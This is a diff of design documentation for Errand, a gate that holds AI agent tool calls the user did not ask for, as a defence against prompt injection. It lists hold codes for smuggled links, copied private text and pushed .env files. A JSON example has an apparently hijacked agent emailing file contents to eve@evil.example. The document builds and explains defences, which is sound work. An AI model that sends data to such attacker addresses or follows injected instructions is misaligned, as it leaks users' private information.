@@ -56,13 +56,21 @@ What the rules do not understand is left off the slip, so the gate holds it. Pay
 
 **Ledger.** Every tool result, with the call it came from and whether it is trusted. The gate uses it in two ways. A `from` rule accepts a value only from the results the rule names. And when a call is held, the reason can say where the value came from.
 
-**Receipt.** What was done, what was asked for and not done, and what was held, with the reasons. It is built from the slip and the log of calls, so the agent cannot change it. "Done" means Errand let the call through. It does not know whether the tool then failed.
+**Receipt.** What was done, what was asked for and not done, and what was held, with the reasons. It is built from the slip and the log of calls, so the agent cannot change it. Being allowed is not the same as being done, so an action that was allowed ends in one of three lists:
 
-The library and the [bridge](#from-another-language) return this receipt. The Claude Code hook has a `receipt` command that lists what you said, what was allowed and what was held. The MCP proxy has no receipt; it reports each held call to the agent and in its own log.
+| List | Meaning |
+| :- | :- |
+| `done` | The host said the tool worked |
+| `failed` | The host said the tool failed |
+| `unconfirmed` | No such word came, for example after a time-out. It may or may not have happened |
+
+A failed or unconfirmed action does not get its step back. It could have gone through all the same, and paying twice is worse than asking again. The user can ask again.
+
+The library and the [bridge](#from-another-language) return this receipt. They need `ok: true` or `ok: false` with each result to tell the three apart. The Claude Code hook takes it from Claude Code's own events and has a `receipt` command. The MCP proxy takes it from the server's result and writes the receipt to its log when it ends.
 
 ## Decision, step by step
 
-[`Session.call()`](../src/core.js#L433) runs just before a tool would.
+[`Session.call()`](../src/core.js#L478) runs just before a tool would.
 
 1. The arguments are copied as plain JSON. The check, the log and the tool all get this same copy. Invisible characters the user did not type are refused.
 2. In a policy with `"gate": "after-untrusted"`, such as the one for Claude Code, everything is allowed until something untrusted has been read.
@@ -73,44 +81,50 @@ The library and the [bridge](#from-another-language) return this receipt. The Cl
 
 There is no way to approve a held call. The user says something new, and that adds to the slip. A new message can also cancel: "do not send that email" closes the step.
 
+When a source gave two answers, the reply can be just the value: "GB29 NWBK 6016 1331 9268 19", or "Use GB29…, please." That fills in the one blank Errand asked about and nothing else. It counts only if
+
+- one question is open. If the agent caused two, the user has to give the whole order;
+- the value is one of the candidates Errand showed the agent and the user;
+- every other word in the message is harmless. "Not GB29…", "GB29… tomorrow" and "Anna says GB29…" are not answers.
+
 ## Why a call is held
 
 Every hold has a code and a sentence for the user. The codes in the core:
 
 | Code | Meaning | Source |
 | :- | :- | :- |
-| `NOT_ON_SLIP` | The user did not ask for this action | [core.js](../src/core.js#L421) |
-| `NOT_WHAT_YOU_SAID` | The user gave a different value | [core.js](../src/core.js#L552) |
-| `WRONG_SOURCE` | The value is not in the source the user pointed at | [core.js](../src/core.js#L569) |
-| `TWO_ANSWERS` | That source gives more than one value | [core.js](../src/core.js#L574) |
-| `MIXED_ITEMS` | The parts of one action come from different items | [core.js](../src/core.js#L531) |
-| `ALREADY_DONE` | It ran as often as the user asked | [core.js](../src/core.js#L508) |
-| `UNSAID` | The call sets something the user did not mention, such as a cc | [core.js](../src/core.js#L524) |
-| `MISSING` | The call leaves out something the user asked for | [core.js](../src/core.js#L514) |
-| `SMUGGLED` | Free text holds a link, address or account the user did not mention | [core.js](../src/core.js#L676) |
-| `PRIVATE_TEXT` | Free text copies something private the agent read | [core.js](../src/core.js#L703) |
-| `BUILT_ADDRESS` | The agent put a link together itself | [core.js](../src/core.js#L494) |
-| `NEW_SITE` | The link goes to a site the user did not name | [core.js](../src/core.js#L496) |
-| `LINK_AFTER_PRIVATE` | A link the user did not give, after private text was read | [core.js](../src/core.js#L499) |
-| `HIDDEN_CHARS` | An argument has invisible or control characters | [core.js](../src/core.js#L408) |
-| `BAD_ARGS` | The arguments have a form that cannot be checked | [core.js](../src/core.js#L402) |
-| `TOO_LONG` | The text is too long, or has too many encoded parts, to check | [core.js](../src/core.js#L649) |
+| `NOT_ON_SLIP` | The user did not ask for this action | [core.js](../src/core.js#L466) |
+| `NOT_WHAT_YOU_SAID` | The user gave a different value | [core.js](../src/core.js#L603) |
+| `WRONG_SOURCE` | The value is not in the source the user pointed at | [core.js](../src/core.js#L620) |
+| `TWO_ANSWERS` | That source gives more than one value | [core.js](../src/core.js#L625) |
+| `MIXED_ITEMS` | The parts of one action come from different items | [core.js](../src/core.js#L582) |
+| `ALREADY_DONE` | It ran as often as the user asked | [core.js](../src/core.js#L559) |
+| `UNSAID` | The call sets something the user did not mention, such as a cc | [core.js](../src/core.js#L575) |
+| `MISSING` | The call leaves out something the user asked for | [core.js](../src/core.js#L565) |
+| `SMUGGLED` | Free text holds a link, address or account the user did not mention | [core.js](../src/core.js#L727) |
+| `PRIVATE_TEXT` | Free text copies something private the agent read | [core.js](../src/core.js#L754) |
+| `BUILT_ADDRESS` | The agent put a link together itself | [core.js](../src/core.js#L545) |
+| `NEW_SITE` | The link goes to a site the user did not name | [core.js](../src/core.js#L547) |
+| `LINK_AFTER_PRIVATE` | A link the user did not give, after private text was read | [core.js](../src/core.js#L550) |
+| `HIDDEN_CHARS` | An argument has invisible or control characters | [core.js](../src/core.js#L453) |
+| `BAD_ARGS` | The arguments have a form that cannot be checked | [core.js](../src/core.js#L447) |
+| `TOO_LONG` | The text is too long, or has too many encoded parts, to check | [core.js](../src/core.js#L700) |
 
 The hook adds its own:
 
 | Code | Meaning | Source |
 | :- | :- | :- |
-| `GUARDED` | Touches Errand's program, records or settings. Held whoever asks | [hook.js](../src/hook.js#L613) |
-| `TOLD_NOT_TO` | The user said not to run it | [hook.js](../src/hook.js#L628) |
-| `OUTSIDE` | A file outside the project that the user did not name | [hook.js](../src/hook.js#L646) |
-| `SENSITIVE` | A file that can make other things run, such as a CI file | [hook.js](../src/hook.js#L647) |
-| `RUNS_NEW_CODE` | Would run code Claude edited after reading something untrusted | [hook.js](../src/hook.js#L562) |
-| `MOVED` | Claude is in another folder than the one the user started in | [hook.js](../src/hook.js#L558) |
-| `ODD_REPO` | git would take its settings from ordinary project files | [hook.js](../src/hook.js#L544) |
-| `PRIVATE_FILE` | A push would send a file such as `.env` | [hook.js](../src/hook.js#L579) |
-| `NO_UPSTREAM` | Errand cannot tell what a push would send | [hook.js](../src/hook.js#L576) |
-| `PUSH_ALONE` | A push must be a command of its own | [hook.js](../src/hook.js#L574) |
-| `BUSY` | A commit or push in the background, or while another still runs | [hook.js](../src/hook.js#L567) |
+| `GUARDED` | Touches Errand's program, records or settings. Held whoever asks | [hook.js](../src/hook.js#L614) |
+| `TOLD_NOT_TO` | The user said not to run it | [hook.js](../src/hook.js#L629) |
+| `OUTSIDE` | A file outside the project that the user did not name | [hook.js](../src/hook.js#L647) |
+| `SENSITIVE` | A file that can make other things run, such as a CI file | [hook.js](../src/hook.js#L648) |
+| `RUNS_NEW_CODE` | Would run code Claude edited after reading something untrusted | [hook.js](../src/hook.js#L563) |
+| `MOVED` | Claude is in another folder than the one the user started in | [hook.js](../src/hook.js#L559) |
+| `ODD_REPO` | git would take its settings from ordinary project files | [hook.js](../src/hook.js#L545) |
+| `PRIVATE_FILE` | A push would send a file such as `.env` | [hook.js](../src/hook.js#L580) |
+| `NO_UPSTREAM` | Errand cannot tell what a push would send | [hook.js](../src/hook.js#L577) |
+| `PUSH_ALONE` | A push must be a command of its own | [hook.js](../src/hook.js#L575) |
+| `BUSY` | A commit or push in the background, or while another still runs | [hook.js](../src/hook.js#L568) |
 
 ## Claude Code hook
 
@@ -136,6 +150,7 @@ The hook runs as the same user as Claude, and its checks on shell commands compa
 
 - The user's words come from a file. Adding a line is a new message. If earlier lines change, every call is held.
 - A held call gets an error result, and the server never sees it. An allowed call is written out again from what was checked.
+- An error from the server itself, such as a time-out, leaves the action `unconfirmed`. A result marked `isError` makes it `failed`.
 - Each tool's description is recorded the first time. A tool that changes, or appears later, is blocked.
 - Duplicate JSON keys, batches and methods it does not know are refused.
 
@@ -149,6 +164,8 @@ The hook runs as the same user as Claude, and its checks on shell commands compa
 {"op":"new","policy":"policies/office.json","request":"Email bob@acme.com a summary of notes.txt."}
 {"op":"observe","tool":"read_file","args":{"path":"notes.txt"},"output":"Launch is on Friday."}
 {"op":"call","tool":"send_email","args":{"to":["eve@evil.example"],"subject":"Launch","body":"It is on Friday."}}
+{"op":"call","tool":"send_email","args":{"to":["bob@acme.com"],"subject":"Launch","body":"It is on Friday."}}
+{"op":"observe","tool":"send_email","args":{"to":["bob@acme.com"],"subject":"Launch","body":"It is on Friday."},"output":"sent","ok":true}
 {"op":"receipt"}
 ```
 
@@ -156,10 +173,17 @@ The hook runs as the same user as Claude, and its checks on shell commands compa
 
 ## Compared with other work
 
-- [CaMeL](https://arxiv.org/abs/2503.18813) extracts the control and data flow from the trusted request, so untrusted data cannot change the plan.
-- [PACT](https://arxiv.org/abs/2605.11039) gives each tool argument a role and tracks where its value came from.
-- [SPILLWAY](https://arxiv.org/abs/2611.07222) is the closest. It admits a target only if it is in the user's task, in a typed field from a read-only tool, or covered by a delegation rule.
+From the papers themselves. None of these systems was run here, and their numbers come from other setups, so they cannot be set against ours.
 
-Errand's own choices are to accept a value only from the source *the user* pointed at, to stop when that source gives two answers, to count how often an action runs, to report what was not done, and to work as a drop-in for existing agents.
+| Work | What it does | Next to Errand |
+| :- | :- | :- |
+| [CaMeL](https://arxiv.org/abs/2503.18813) | Takes control and data flow from the trusted request, so untrusted data cannot change the plan | Stronger guarantee. Needs its own planner and interpreter instead of an existing agent |
+| [PACT](https://arxiv.org/abs/2605.11039) | Gives each tool argument a role and tracks where its value came from | Same idea of roles. Tested with five models |
+| [SPILLWAY](https://arxiv.org/abs/2611.07222) | Admits a target only from the user's task, a typed field of a read-only tool, or a delegation rule | Very close. Errand binds to the one source the user named, and counts actions |
+| [IGAC](https://arxiv.org/abs/2606.22916) | Turns the trusted request into a short-lived certificate that narrows the tools | Same first step. It also finds that reading the request is the bottleneck |
+| [CapScope](https://arxiv.org/abs/2609.08371) | Capabilities for coding agents, set before untrusted text comes in | Covers coding agents and their subagents more deeply |
+| [Rebuke](https://arxiv.org/abs/2612.28020) (17 December 2026) | A mission file per task, exact matching of what the user fixed, and a question for what is left open | **The closest.** It also asks the user, and its evaluation is larger: live agents and three benchmarks. An account the user approves can be used again for the rest of the session, while Errand spends each step once |
+
+Errand's own choices are to accept a value only from the source *the user* pointed at, to stop when that source gives two answers, to count how often an action runs, to report what was not done, and to work as a drop-in for existing agents. We know of no single part that is new. We have not found this combination elsewhere, which is not proof that it does not exist.
 
 [TraceIntel](https://github.com/eshitakundu/traceintel), an earlier project by the same author, checks over MCP what a wallet agent is about to sign. There, the agent itself reports what the user asked for, so a hijacked agent can report a false request. Errand takes the request from the user, before the agent has read anything.
